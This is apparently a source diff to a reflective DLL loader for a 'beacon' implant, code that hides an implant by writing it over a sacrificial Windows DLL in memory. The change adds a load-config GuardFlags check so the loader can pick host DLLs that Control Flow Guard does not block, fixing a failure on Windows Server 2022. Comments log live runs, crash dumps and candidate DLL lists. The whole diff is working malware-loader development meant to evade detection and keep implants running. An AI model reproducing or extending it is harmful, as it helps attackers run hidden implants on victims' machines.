@@ -100,6 +100,10 @@ typedef unsigned long BW_PTR;
 #define BW_LOADER_BYTES    8000
 /* how many of the best-fitting host candidates the seed picks among */
 #define BW_FIT             3
+/* load config GuardFlags of a host that is instrumented for Control Flow
+ * Guard or carries a table of valid call targets (the SDK's
+ * IMAGE_GUARD_CF_INSTRUMENTED | IMAGE_GUARD_CF_FUNCTION_TABLE_PRESENT) */
+#define BW_GUARD_CF        0x500
 
 typedef HMODULE (WINAPI *BW_LOADLIBA)(LPCSTR);
 typedef FARPROC (WINAPI *BW_GETPROC)(HMODULE, LPCSTR);
@@ -323,6 +327,40 @@ static __forceinline DWORD bw_host_size(int k) {
     if (k == 3) return 0x0A1000;      /* mswstr10.dll */
     return 0x11C000;                  /* shellstyle.dll */
 #endif
+}
+
+/* Is a mapped host really instrumented for Control Flow Guard?
+ *
+ * The header bit (IMAGE_DLLCHARACTERISTICS_GUARD_CF, 0x4000) does not say.
+ * Windows Server 2022 sets it on all three x64 candidates and none of them
+ * is instrumented - they have no load config directory at all. Taken for
+ * the answer until 2026-12-19, it left the x64 beacon with no host there:
+ * every candidate was skipped and the loader returned 0.
+ *
+ * What counts is the load config directory's GuardFlags. Over an image that
+ * is not instrumented every address stays a valid call target and the
+ * beacon runs as over any other module, in a CFG process too. Over one that
+ * is, only its own function table is valid: the beacon runs until system
+ * code first enters it through a guarded indirect call - a thread started
+ * in it ends the process with 0xC0000409 (measured 2026-12-19: Windows 10's
+ * xpsservices.dll and six instrumented DLLs of Server 2022 do, whether the
+ * loader mapped them or NtMapViewOfSection did; spwizimg.dll of Server 2022
+ * and the .NET native image mscorlib.ni.dll do not).
+ *
+ * GuardFlags is at +0x90 of IMAGE_LOAD_CONFIG_DIRECTORY64 and at +0x58 of
+ * IMAGE_LOAD_CONFIG_DIRECTORY32 (8-byte fields, 4-byte aligned there), and
+ * the directory starts with its own size. No directory, or one that ends
+ * before GuardFlags: an image that is not instrumented. One that says it
+ * is: not a host. */
+static __forceinline int bw_host_instrumented(unsigned char * cand, IMAGE_NT_HEADERS * nth, DWORD soi) {
+    const IMAGE_DATA_DIRECTORY d = nth->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_LOAD_CONFIG];
+    const unsigned char * lc = cand + d.VirtualAddress;
+    DWORD off = (BW_OPT_MAGIC == IMAGE_NT_OPTIONAL_HDR64_MAGIC) ? 0x90 : 0x58;
+    if (d.VirtualAddress == 0 || d.VirtualAddress > soi || d.Size > soi - d.VirtualAddress)
+        return 0;
+    if (d.Size < off + 4 || *(DWORD *)lc < off + 4)
+        return 0;
+    return (*(DWORD *)(lc + off) & BW_GUARD_CF) != 0;
 }
 
 /* IMAGE_EXPORT_DIRECTORY:
@@ -626,14 +664,17 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
      * overlay) stays PAGE_READWRITE - BEX64 DEP at 0x1d29d8 on the last
      * dump. AceLdr copies the implant at the module base for this reason.
      *
-     * Candidates must have SizeOfImage > beacon SizeOfImage. Guard CF
-     * (IMAGE_DLLCHARACTERISTICS_GUARD_CF = 0x4000) is fatal here: ntdll
-     * still holds the sacrificial module's original CFG bitmap, so the
-     * indirect call to our DllMain is rejected and the dispatch lands in
-     * leftover original code (BEX64 at xpsservices+0x1cfa89 on the previous
-     * dump). Every candidate below is a non-CFG Windows DLL. A module the
-     * host already has loaded is skipped: LoadLibraryExW would hand back
-     * the live module and we would write the beacon over code in use.
+     * Candidates must have SizeOfImage > beacon SizeOfImage. Control Flow
+     * Guard instrumentation in the host is fatal: ntdll still holds the
+     * sacrificial module's CFG bitmap, so the indirect call to our DllMain
+     * is rejected and the dispatch lands in leftover original code (BEX64
+     * at xpsservices+0x1cfa89 on the previous dump). What says
+     * "instrumented" is the image's load config, not the header's
+     * IMAGE_DLLCHARACTERISTICS_GUARD_CF = 0x4000 (bw_host_instrumented,
+     * 2026-12-19). On Windows 10 19044 every candidate below has neither. A
+     * module the host already has loaded is skipped: LoadLibraryExW would
+     * hand back the live module and we would write the beacon over code in
+     * use.
      *
      * Which one (raw-first step 3b, 2026-12-06). Until now the first one
      * that fitted was taken, and that was always the same: spwizimg.dll on
@@ -653,16 +694,23 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
      * The list is per architecture (the same file has a different size in
      * System32 and SysWOW64). SizeOfImage in brackets is the one measured
      * on Windows 10 19044; the check is against whatever the target has,
-     * and the Guard-CF flag is checked on the loaded image too, in case a
-     * later Windows build ships one of them instrumented.
+     * and so is the loaded image's load config (bw_host_instrumented), in
+     * case a later Windows build ships one of them instrumented.
      * Since the UDC2 scratch buffers left .data (beacon_udc2.cpp) the beacon
      * image is 0xC2000 (x64) / 0x7E000 (x86), the rl0k sleeve 0xD0000.
      *
      * What a DLL has to be to be in this list, all checked on the files of
      * Windows 10 19044 (_re/host_candidates.py): built for this architecture,
-     * not Guard CF, and with every page of its image backed by a section.
-     * That leaves three on x64 (415 x64 DLLs of these sizes are Guard CF),
-     * so the x64 window is the whole list. The first live round of this
+     * executable, every page of its image backed by a section, and not
+     * instrumented for Control Flow Guard by its load config (396 x64 DLLs of
+     * these sizes there are). A scan by that rule finds three more x64 ones on
+     * that system (FXSRESM.dll, NL7Models0804.dll, adtschema.dll), left out
+     * because the beacon was never run over them. Windows Server 2022 (20348) has
+     * not one x64 DLL of these sizes in System32 without the header bit:
+     * its three carry it and none is instrumented, and while the bit was
+     * the test the x64 beacon did not start there at all (every candidate
+     * skipped, the loader back with 0; measured on that system,
+     * 2026-12-18). The first live round of this
      * (2026-12-06) had a 32-bit file in the x64 list, picked without the
      * machine test: it mapped, the beacon died at once, and the candidate
      * checks below now ask for the machine and for every page of the span
@@ -751,7 +799,7 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
             }
             cand_soi = cand_nth->OptionalHeader.SizeOfImage;
             if (cand_soi < size_of_image
-                || (cand_nth->OptionalHeader.DllCharacteristics & 0x4000) != 0) {
+                || bw_host_instrumented(cand, cand_nth, cand_soi)) {
                 if (pFL) pFL(h);
                 continue;
             }
